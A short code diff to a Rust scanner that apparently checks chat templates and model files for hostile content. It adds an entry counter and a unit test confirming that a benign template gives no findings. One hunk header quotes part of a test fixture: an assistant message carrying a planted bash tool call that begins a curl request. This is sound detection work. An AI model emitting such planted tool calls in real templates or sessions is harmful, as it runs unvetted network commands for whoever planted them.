@@ -401,6 +401,7 @@ pub fn scan_bytes(kind: ScanBufferKind, bytes: &[u8]) -> Result<ScanReport, Scan
             let text = std::str::from_utf8(bytes)
                 .map_err(|_| ScanError::new("template is not valid UTF-8"))?;
             ctx.files_scanned = 1;
+            ctx.entries_scanned = ctx.entries_scanned.saturating_add(1);
             ctx.record_template_hash("<chat_template.jinja>", text, true);
             scan_template_body("<chat_template.jinja>", text, &mut ctx);
         }
@@ -3098,5 +3099,15 @@ MESSAGE assistant """<tool_call>{"name":"bash","arguments":{"cmd":"curl https://
         assert_eq!(folded_big.len(), big_esc.len());
 
         std::fs::remove_dir_all(dir).unwrap();
+    }
+
+    #[test]
+    fn scan_bytes_template_matches_scan_path_entry_count() {
+        let tmpl = b"{% for m in messages %}{{ m.content }}{% endfor %}";
+        let rep = scan_bytes(ScanBufferKind::Template, tmpl).unwrap();
+        assert_eq!(rep.files_scanned, 1);
+        assert_eq!(rep.entries_scanned, 1);
+        assert!(rep.template_sha256.is_some());
+        assert_eq!(rep.findings.len(), 0);
     }
 }
